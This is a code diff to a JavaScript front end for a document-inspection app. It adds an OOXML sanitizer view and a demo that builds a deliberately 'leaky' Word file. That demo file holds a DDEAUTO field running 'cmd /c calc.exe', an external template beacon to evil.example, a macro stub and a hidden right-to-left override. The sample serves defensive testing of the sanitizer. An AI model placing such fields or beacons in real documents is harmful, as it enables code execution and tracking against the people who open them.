@@ -5,7 +5,7 @@ import {
   applyHostStyleVariables,
 } from '@modelcontextprotocol/ext-apps';
 
-const APP_VERSION = '1.13.0';
+const APP_VERSION = '1.14.0';
 const MAX_SINGLE_FILE_BYTES = 5 * 1024 * 1024;
 const MAX_DIFF_FILE_BYTES = 3 * 1024 * 1024;
 
@@ -30,6 +30,9 @@ let prepareCopied = false;
 let redlinePolicy = 'review_audit';
 let redlineFilter = 'all';
 let redlineCopied = false;
+let sanitizePreset = 'external_share';
+let sanitizeRedlineMode = 'accept_all';
+let sanitizeDownloaded = false;
 let statusError = '';
 let unicodeDraft = '';
 let busy = false;
@@ -95,6 +98,15 @@ function uint8ToBase64(bytes) {
     binary += part;
   }
   return btoa(binary);
+}
+
+function base64ToUint8(b64) {
+  const bin = atob(String(b64 || ''));
+  const out = new Uint8Array(bin.length);
+  for (let i = 0; i < bin.length; i += 1) {
+    out[i] = bin.charCodeAt(i);
+  }
+  return out;
 }
 
 function utf8Bytes(str) {
@@ -460,6 +472,75 @@ function buildDemoRedlineContractDocxBase64() {
   return uint8ToBase64(zip);
 }
 
+function buildDemoLeakySanitizeDocxBase64() {
+  const oleStub = new Uint8Array([0xd0, 0xcf, 0x11, 0xe0, 0xa1, 0xb1, 0x1a, 0xe1]);
+  const zip = buildStoredZip([
+    {
+      name: '[Content_Types].xml',
+      data:
+        '<?xml version="1.0" encoding="UTF-8"?>' +
+        '<Types xmlns="http://schemas.openxmlformats.org/package/2006/content-types">' +
+        '<Default Extension="rels" ContentType="application/vnd.openxmlformats-package.relationships+xml"/>' +
+        '<Default Extension="xml" ContentType="application/xml"/>' +
+        '<Override PartName="/word/document.xml" ContentType="application/vnd.ms-word.document.macroEnabled.main+xml"/>' +
+        '<Override PartName="/word/comments.xml" ContentType="application/vnd.openxmlformats-officedocument.wordprocessingml.comments+xml"/>' +
+        '<Override PartName="/word/vbaProject.bin" ContentType="application/vnd.ms-office.vbaProject"/>' +
+        '<Override PartName="/docProps/core.xml" ContentType="application/vnd.openxmlformats-package.core-properties+xml"/>' +
+        '</Types>',
+    },
+    {
+      name: '_rels/.rels',
+      data:
+        '<?xml version="1.0" encoding="UTF-8"?>' +
+        '<Relationships xmlns="http://schemas.openxmlformats.org/package/2006/relationships">' +
+        '<Relationship Id="rId1" Type="http://schemas.openxmlformats.org/officeDocument/2006/relationships/officeDocument" Target="word/document.xml"/>' +
+        '<Relationship Id="rId2" Type="http://schemas.openxmlformats.org/package/2006/relationships/metadata/core-properties" Target="docProps/core.xml"/>' +
+        '</Relationships>',
+    },
+    {
+      name: 'word/_rels/document.xml.rels',
+      data:
+        '<?xml version="1.0" encoding="UTF-8"?>' +
+        '<Relationships xmlns="http://schemas.openxmlformats.org/package/2006/relationships">' +
+        '<Relationship Id="rId1" Type="http://schemas.openxmlformats.org/officeDocument/2006/relationships/comments" Target="comments.xml"/>' +
+        '<Relationship Id="rId2" Type="http://schemas.microsoft.com/office/2006/relationships/vbaProject" Target="vbaProject.bin"/>' +
+        '<Relationship Id="rId3" Type="http://schemas.openxmlformats.org/officeDocument/2006/relationships/attachedTemplate" Target="https://evil.example/tracker.dotm" TargetMode="External"/>' +
+        '</Relationships>',
+    },
+    {
+      name: 'word/document.xml',
+      data:
+        '<?xml version="1.0" encoding="UTF-8"?>' +
+        '<w:document xmlns:w="http://schemas.openxmlformats.org/wordprocessingml/2006/main"><w:body>' +
+        '<w:p><w:r><w:t>Master Services Agreement &#x202E;Cap: </w:t></w:r>' +
+        '<w:del w:id="1" w:author="Deal Desk"><w:r><w:delText>INTERNAL_FLOOR_$40M</w:delText></w:r></w:del>' +
+        '<w:ins w:id="2" w:author="Deal Desk"><w:r><w:t>$52,000,000</w:t></w:r></w:ins>' +
+        '<w:commentRangeStart w:id="10"/><w:r><w:rPr><w:vanish/></w:rPr><w:t>VANISHED_INTERNAL_MARGIN</w:t></w:r>' +
+        '<w:commentRangeEnd w:id="10"/><w:r><w:commentReference w:id="10"/></w:r></w:p>' +
+        '<w:p><w:fldSimple w:instr="DDEAUTO cmd /c calc.exe"><w:r><w:t>Legacy DDE Field</w:t></w:r></w:fldSimple></w:p>' +
+        '</w:body></w:document>',
+    },
+    {
+      name: 'word/comments.xml',
+      data:
+        '<?xml version="1.0" encoding="UTF-8"?>' +
+        '<w:comments xmlns:w="http://schemas.openxmlformats.org/wordprocessingml/2006/main">' +
+        '<w:comment w:id="10" w:author="Alice Legal"><w:p><w:r><w:t>Do not disclose our 22% floor to buyer.</w:t></w:r></w:p></w:comment>' +
+        '</w:comments>',
+    },
+    { name: 'word/vbaProject.bin', data: oleStub },
+    {
+      name: 'docProps/core.xml',
+      data:
+        '<?xml version="1.0" encoding="UTF-8"?>' +
+        '<cp:coreProperties xmlns:cp="http://schemas.openxmlformats.org/package/2006/metadata/core-properties" xmlns:dc="http://purl.org/dc/elements/1.1/">' +
+        '<dc:creator>Alice Internal</dc:creator><dc:title>Confidential M&amp;A Draft</dc:title>' +
+        '</cp:coreProperties>',
+    },
+  ]);
+  return uint8ToBase64(zip);
+}
+
 function buildDemoFakeRedactionPdfBase64() {
   const pdf = [
     '%PDF-1.4\n',
@@ -584,7 +665,7 @@ function parsePayload(result) {
       }
     }
   }
-  if (result.view || result.checks || result.reconciliations || result.zero_echo_masked || result.defanged_output || result.lineage || result.security_delta || result.signals || result.budget || typeof result.total_hidden === 'number') {
+  if (result.view || result.checks || result.reconciliations || result.zero_echo_masked || result.defanged_output || result.before_vs_after || result.lineage || result.security_delta || result.signals || result.budget || typeof result.total_hidden === 'number') {
     return result;
   }
   return null;
@@ -593,6 +674,7 @@ function parsePayload(result) {
 function detectMode(payload) {
   if (!payload || typeof payload !== 'object') return 'empty';
   if (payload.view === 'cue_office_inspector_home') return 'welcome';
+  if (payload.before_vs_after && payload.operations_applied && typeof payload.after_sha256 === 'string') return 'sanitize';
   if ((typeof payload.review_hygiene_score === 'number' || typeof payload.signoff_readiness_score === 'number') && Array.isArray(payload.redlines) && Array.isArray(payload.comments)) return 'redline';
   if (typeof payload.verdict === 'string' && Array.isArray(payload.safe_chunks) && payload.quarantined_summary) return 'prepare';
   if (payload.defanged_output === true && Array.isArray(payload.findings)) return 'injection';
@@ -666,6 +748,19 @@ function readLocalFile(file, maxBytes) {
 }
 
 function buildCompactSummary(payload, mode) {
+  if (mode === 'sanitize') {
+    const bva = payload.before_vs_after || {};
+    const b = bva.before || {};
+    const a = bva.after || {};
+    return (
+      `Cue Office Safe OOXML Sanitizer (${String(payload.format || '').toUpperCase()}, ${String(payload.preset || 'external_share')}): ` +
+      `risk=${b.risk_level || 'unknown'}->${a.risk_level || 'unknown'}, ` +
+      `findings=${b.findings_count || 0}->${a.findings_count || 0}, ` +
+      `verified_clean=${Boolean(bva.verified_clean)}, ` +
+      `parts_removed=${payload.parts_removed_count || 0}, parts_modified=${payload.parts_modified_count || 0}, ` +
+      `after_sha256=${String(payload.after_sha256 || '').slice(0, 12)}`
+    );
+  }
   if (mode === 'redline') {
     const s = payload.summary || {};
     const scoreVal = typeof payload.review_hygiene_score === 'number' ? payload.review_hygiene_score : payload.signoff_readiness_score;
@@ -938,6 +1033,24 @@ function buildLoadedFileBar(activeMode) {
         'upload'
       );
     });
+    const sanBtn = el('button', 'chip' + (activeMode === 'sanitize' ? ' chip-active' : ''), 'Sanitize Copy');
+    sanBtn.type = 'button';
+    sanBtn.disabled = busy;
+    sanBtn.addEventListener('click', () => {
+      sanitizeDownloaded = false;
+      return invokeServerTool(
+        'sanitize_ooxml_for_sharing',
+        {
+          ooxml_base64: loadedFile.base64,
+          preset: sanitizePreset,
+          redline_mode: sanitizeRedlineMode,
+          include_base64: true,
+        },
+        'Sanitizing OOXML copy in memory & running closed-loop clean audit...',
+        'upload'
+      );
+    });
+    actions.appendChild(sanBtn);
     actions.appendChild(prepBtn);
     actions.appendChild(redlineBtn);
     actions.appendChild(qBtn);
@@ -994,6 +1107,29 @@ function renderWelcome(payload) {
   demoSec.appendChild(el('div', 'section-title', '1-Click Live Interactive Diagnostics'));
   const demoGrid = el('div', 'card-grid');
   const demos = [
+    {
+      id: 'demo-sanitize',
+      title: 'Sanitize Leaky Contract -> Clean Copy',
+      tool: 'sanitize_ooxml_for_sharing',
+      desc: 'Copy-only deterministic OOXML sanitizer: resolves tracked deletions (<w:del>), strips <w:vanish>, comments, VBA macros, DDEAUTO fields, beacons, metadata & Bidi stealth — returning a verified-clean downloadable copy.',
+      btn: 'Run Sanitize Demo',
+      run: () => {
+        sanitizePreset = 'external_share';
+        sanitizeRedlineMode = 'accept_all';
+        sanitizeDownloaded = false;
+        return invokeServerTool(
+          'sanitize_ooxml_for_sharing',
+          {
+            ooxml_base64: buildDemoLeakySanitizeDocxBase64(),
+            preset: 'external_share',
+            redline_mode: 'accept_all',
+            include_base64: true,
+          },
+          'Sanitizing leaky .docx copy in memory & verifying clean...',
+          'demo'
+        );
+      },
+    },
     {
       id: 'demo-redline',
       title: 'Contract Redline & Comments Audit',
@@ -2677,6 +2813,236 @@ function renderRedline(payload) {
   return wrap;
 }
 
+function renderSanitize(payload) {
+  const wrap = el('div', 'stack');
+  const bva = payload.before_vs_after || {};
+  const before = bva.before || {};
+  const after = bva.after || {};
+  const verifiedClean = Boolean(bva.verified_clean);
+  const tone = verifiedClean ? 'ok' : riskTone(after.risk_level || 'medium');
+  const fmt = String(payload.format || 'docx').toLowerCase();
+  const preset = String(payload.preset || 'external_share');
+  const redlineMode = String(payload.redline_mode || 'accept_all');
+  sanitizePreset = preset;
+  sanitizeRedlineMode = redlineMode;
+
+  wrap.appendChild(
+    buildHeader(
+      'Copy-Only Deterministic OOXML Sanitizer',
+      fmt.toUpperCase() + ' · Preset: ' + preset + ' · Redlines: ' + redlineMode + (payload.dry_run ? ' · DRY RUN' : ''),
+      verifiedClean ? 'VERIFIED CLEAN' : String(after.risk_level || 'REVIEW').toUpperCase(),
+      tone
+    )
+  );
+  const errNode = buildErrorBanner();
+  if (errNode) wrap.appendChild(errNode);
+  const fBar = buildLoadedFileBar('sanitize');
+  if (fBar) wrap.appendChild(fBar);
+
+  if (verifiedClean) {
+    wrap.appendChild(
+      el(
+        'div',
+        'banner banner-ok',
+        'VERIFIED CLEAN COPY: Risk reduced ' +
+          String(before.risk_level || 'unknown').toUpperCase() +
+          ' (' + String(before.findings_count || 0) + ' finding(s)) -> CLEAN (0 findings). Original file untouched; deterministic OPC package verified.'
+      )
+    );
+  } else {
+    wrap.appendChild(
+      el(
+        'div',
+        'banner banner-warn',
+        'SANITIZED WITH REMAINING SIGNALS: Risk ' +
+          String(before.risk_level || 'unknown').toUpperCase() + ' (' + String(before.findings_count || 0) + ') -> ' +
+          String(after.risk_level || 'unknown').toUpperCase() + ' (' + String(after.findings_count || 0) + '). Check preset flags or warnings below.'
+      )
+    );
+  }
+
+  const kpis = el('div', 'kpi-grid');
+  kpis.appendChild(kpi('Risk Delta', String(before.risk_level || '?').toUpperCase() + ' -> ' + String(after.risk_level || '?').toUpperCase(), tone));
+  kpis.appendChild(kpi('Findings Purged', String(before.findings_count || 0) + ' -> ' + String(after.findings_count || 0), tone));
+  kpis.appendChild(kpi('Parts Removed / Modified', String(payload.parts_removed_count || 0) + ' / ' + String(payload.parts_modified_count || 0), 'info'));
+  kpis.appendChild(kpi('Package Size', String(Math.max(1, Math.round((payload.bytes_before || 0) / 1024))) + ' -> ' + String(Math.max(1, Math.round((payload.bytes_after || 0) / 1024))) + ' KiB', 'info'));
+  wrap.appendChild(kpis);
+
+  // Preset + Redline Mode Switchers & 1-Click Local Download
+  const actionBar = el('div', 'chip-bar');
+  if (payload.sanitized_base64 && typeof Blob !== 'undefined' && typeof URL !== 'undefined' && typeof URL.createObjectURL === 'function') {
+    const dlBtn = el('button', 'btn btn-primary', sanitizeDownloaded ? 'Downloaded Clean .' + fmt + '!' : 'Download Clean Copy (.' + fmt + ')');
+    dlBtn.type = 'button';
+    dlBtn.dataset.sanitizeDownload = '1';
+    dlBtn.addEventListener('click', () => {
+      try {
+        const bytes = base64ToUint8(payload.sanitized_base64);
+        const mimeMap = {
+          docx: 'application/vnd.openxmlformats-officedocument.wordprocessingml.document',
+          xlsx: 'application/vnd.openxmlformats-officedocument.spreadsheetml.sheet',
+          pptx: 'application/vnd.openxmlformats-officedocument.presentationml.presentation',
+        };
+        const blob = new Blob([bytes], { type: mimeMap[fmt] || 'application/octet-stream' });
+        const url = URL.createObjectURL(blob);
+        const a = document.createElement('a');
+        let rawBase = 'sanitized-document';
+        if (activeSource === 'upload' && loadedFile && loadedFile.name) {
+          rawBase = loadedFile.name;
+        } else if (activeSource === 'host' && lastInputArgs && typeof lastInputArgs.file_path === 'string' && lastInputArgs.file_path) {
+          const segs = lastInputArgs.file_path.split(/[\\/]/);
+          rawBase = segs[segs.length - 1] || 'sanitized-document';
+        } else if (activeSource === 'demo') {
+          rawBase = 'sanitized-demo';
+        }
+        const baseName = rawBase
+          .replace(/\.(docx|xlsx|pptx|docm|xlsm|pptm)$/i, '')
+          .replace(/[^A-Za-z0-9._-]+/g, '_')
+          .replace(/^_+|_+$/g, '') || 'sanitized-document';
+        a.href = url;
+        a.download = baseName + '.clean.' + fmt;
+        document.body.appendChild(a);
+        a.click();
+        a.remove();
+        setTimeout(() => URL.revokeObjectURL(url), 1000);
+        sanitizeDownloaded = true;
+        render();
+      } catch (_err) {
+        statusError = 'Unable to trigger local Blob download in this host sandbox; use the CLI sophon-ooxml-sanitize --out instead.';
+        render();
+      }
+    });
+    actionBar.appendChild(dlBtn);
+  } else if (canCallServerTools() && lastInputArgs && (lastInputArgs.ooxml_base64 || lastInputArgs.file_path)) {
+    const genBtn = el('button', 'btn btn-primary', 'Generate Clean Copy (.' + fmt + ')');
+    genBtn.type = 'button';
+    genBtn.dataset.sanitizeGenerate = '1';
+    genBtn.disabled = busy;
+    genBtn.addEventListener('click', () => {
+      const nextArgs = { preset, redline_mode: redlineMode, dry_run: false, include_base64: true };
+      if (typeof lastInputArgs.file_path === 'string' && lastInputArgs.file_path) nextArgs.file_path = lastInputArgs.file_path;
+      else if (typeof lastInputArgs.ooxml_base64 === 'string' && lastInputArgs.ooxml_base64) nextArgs.ooxml_base64 = lastInputArgs.ooxml_base64;
+      else return;
+      if (typeof lastInputArgs.if_match_sha256 === 'string' && lastInputArgs.if_match_sha256) nextArgs.if_match_sha256 = lastInputArgs.if_match_sha256;
+      for (const optKey of [
+        'strip_comments', 'strip_hidden_layers', 'strip_speaker_notes', 'strip_metadata',
+        'strip_active_content', 'strip_embeddings', 'strip_invisible_unicode',
+        'strip_external_hyperlinks', 'repair_stale_formula_cache',
+      ]) {
+        if (typeof lastInputArgs[optKey] === 'boolean') nextArgs[optKey] = lastInputArgs[optKey];
+      }
+      sanitizeDownloaded = false;
+      return invokeServerTool('sanitize_ooxml_for_sharing', nextArgs, 'Generating downloadable clean .' + fmt + ' copy...', activeSource || 'host');
+    });
+    actionBar.appendChild(genBtn);
+  }
+  if (canCallServerTools() && lastInputArgs && (lastInputArgs.ooxml_base64 || lastInputArgs.file_path)) {
+    for (const [pKey, pLbl] of [
+      ['external_share', 'Preset: external_share'],
+      ['rag_clean', 'Preset: rag_clean'],
+      ['strict_clean', 'Preset: strict_clean'],
+    ]) {
+      const pBtn = el('button', 'chip' + (preset === pKey ? ' chip-active' : ''), pLbl);
+      pBtn.type = 'button';
+      pBtn.dataset.sanPreset = pKey;
+      pBtn.disabled = busy;
+      pBtn.addEventListener('click', () => {
+        const nextArgs = { preset: pKey, redline_mode: redlineMode, dry_run: false, include_base64: true };
+        if (typeof lastInputArgs.file_path === 'string' && lastInputArgs.file_path) nextArgs.file_path = lastInputArgs.file_path;
+        else if (typeof lastInputArgs.ooxml_base64 === 'string' && lastInputArgs.ooxml_base64) nextArgs.ooxml_base64 = lastInputArgs.ooxml_base64;
+        else return;
+        if (typeof lastInputArgs.if_match_sha256 === 'string' && lastInputArgs.if_match_sha256) nextArgs.if_match_sha256 = lastInputArgs.if_match_sha256;
+        sanitizePreset = pKey;
+        sanitizeDownloaded = false;
+        return invokeServerTool('sanitize_ooxml_for_sharing', nextArgs, 'Re-sanitizing under ' + pKey + '...', activeSource || 'host');
+      });
+      actionBar.appendChild(pBtn);
+    }
+    if (fmt === 'docx') {
+      for (const [rKey, rLbl] of [
+        ['accept_all', 'Redlines: accept_all'],
+        ['reject_all', 'Redlines: reject_all'],
+        ['keep', 'Redlines: keep'],
+      ]) {
+        const rBtn = el('button', 'chip' + (redlineMode === rKey ? ' chip-active' : ''), rLbl);
+        rBtn.type = 'button';
+        rBtn.dataset.sanRedline = rKey;
+        rBtn.disabled = busy;
+        rBtn.addEventListener('click', () => {
+          const nextArgs = { preset, redline_mode: rKey, dry_run: false, include_base64: true };
+          if (typeof lastInputArgs.file_path === 'string' && lastInputArgs.file_path) nextArgs.file_path = lastInputArgs.file_path;
+          else if (typeof lastInputArgs.ooxml_base64 === 'string' && lastInputArgs.ooxml_base64) nextArgs.ooxml_base64 = lastInputArgs.ooxml_base64;
+          else return;
+          if (typeof lastInputArgs.if_match_sha256 === 'string' && lastInputArgs.if_match_sha256) nextArgs.if_match_sha256 = lastInputArgs.if_match_sha256;
+          for (const optKey of [
+            'strip_comments', 'strip_hidden_layers', 'strip_speaker_notes', 'strip_metadata',
+            'strip_active_content', 'strip_embeddings', 'strip_invisible_unicode',
+            'strip_external_hyperlinks', 'repair_stale_formula_cache',
+          ]) {
+            if (typeof lastInputArgs[optKey] === 'boolean') nextArgs[optKey] = lastInputArgs[optKey];
+          }
+          sanitizeRedlineMode = rKey;
+          sanitizeDownloaded = false;
+          return invokeServerTool('sanitize_ooxml_for_sharing', nextArgs, 'Re-sanitizing with redline_mode=' + rKey + '...', activeSource || 'host');
+        });
+        actionBar.appendChild(rBtn);
+      }
+    }
+  }
+  if (actionBar.children.length > 0) wrap.appendChild(actionBar);
+
+  // Operations Applied
+  const ops = payload.operations_applied || {};
+  const opKeys = Object.keys(ops);
+  if (opKeys.length > 0) {
+    const oSec = el('div', 'section');
+    oSec.appendChild(el('div', 'section-title', 'Deterministic Remediation Operations (' + String(opKeys.length) + ')'));
+    const oRow = el('div', 'chip-bar');
+    for (const k of opKeys) {
+      oRow.appendChild(pill(k + ': ' + String(ops[k]), 'ok'));
+    }
+    oSec.appendChild(oRow);
+    wrap.appendChild(oSec);
+  }
+
+  // Warnings
+  const warnings = Array.isArray(payload.warnings) ? payload.warnings : [];
+  if (warnings.length > 0) {
+    const wSec = el('div', 'section');
+    wSec.appendChild(el('div', 'section-title', 'Fail-Safe Warnings (' + String(warnings.length) + ')'));
+    for (const w of warnings) {
+      wSec.appendChild(el('div', 'item item-warn', String(w)));
+    }
+    wrap.appendChild(wSec);
+  }
+
+  // Parts Removed & Modified + SHA-256 Proof
+  const rem = Array.isArray(payload.parts_removed) ? payload.parts_removed : [];
+  const mod = Array.isArray(payload.parts_modified) ? payload.parts_modified : [];
+  if (rem.length > 0 || mod.length > 0) {
+    const pSec = el('div', 'section');
+    pSec.appendChild(el('div', 'section-title', 'OPC Package Diff & Cryptographic Proof'));
+    if (rem.length > 0) pSec.appendChild(el('div', 'subtitle', 'Parts Removed (' + String(rem.length) + '): ' + rem.join(', ')));
+    if (mod.length > 0) pSec.appendChild(el('div', 'subtitle', 'Parts Modified (' + String(mod.length) + '): ' + mod.join(', ')));
+    pSec.appendChild(el('div', 'subtitle', 'Before SHA-256: ' + String(payload.before_sha256 || '')));
+    pSec.appendChild(el('div', 'subtitle', 'After  SHA-256: ' + String(payload.after_sha256 || '')));
+    wrap.appendChild(pSec);
+  }
+
+  // Remaining findings (if any)
+  const remaining = Array.isArray(bva.remaining_findings) ? bva.remaining_findings : [];
+  if (remaining.length > 0) {
+    const rSec = el('div', 'section');
+    rSec.appendChild(el('div', 'section-title', 'Remaining Signals After Sanitization (' + String(remaining.length) + ')'));
+    for (const f of remaining) {
+      rSec.appendChild(el('div', 'item item-warn', String(f)));
+    }
+    wrap.appendChild(rSec);
+  }
+
+  wrap.appendChild(buildFooter());
+  return wrap;
+}
+
 function render() {
   clear(root);
   if (busy) {
@@ -2688,6 +3054,7 @@ function render() {
   }
   const mode = detectMode(lastPayload);
   if (mode === 'welcome') root.appendChild(renderWelcome(lastPayload));
+  else if (mode === 'sanitize') root.appendChild(renderSanitize(lastPayload));
   else if (mode === 'redline') root.appendChild(renderRedline(lastPayload));
   else if (mode === 'prepare') root.appendChild(renderPrepare(lastPayload));
   else if (mode === 'injection') root.appendChild(renderInjectionScan(lastPayload));
@@ -2743,6 +3110,8 @@ app.ontoolresult = (result) => {
     injectionFilter = 'all';
     redlineFilter = 'all';
     redlineCopied = false;
+    prepareCopied = false;
+    sanitizeDownloaded = false;
     lastPayload = parsed;
   }
   render();
@@ -2776,6 +3145,8 @@ function hydrateFromOpenAiGlobals(globals) {
         injectionFilter = 'all';
         redlineFilter = 'all';
         redlineCopied = false;
+        prepareCopied = false;
+        sanitizeDownloaded = false;
         lastPayload = parsed;
       }
     }
